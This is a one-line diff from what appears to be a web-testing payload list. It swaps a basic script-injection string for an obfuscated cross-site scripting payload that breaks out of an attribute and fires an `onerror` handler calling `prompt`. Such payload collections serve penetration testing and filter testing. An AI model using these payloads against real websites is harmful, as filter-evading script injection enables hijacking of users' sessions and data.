@@ -1,1 +1,1 @@
-‘; alert(1);
+[XSS]("><img/src=@&#32;&#13; onerror = prompt('&#49;')
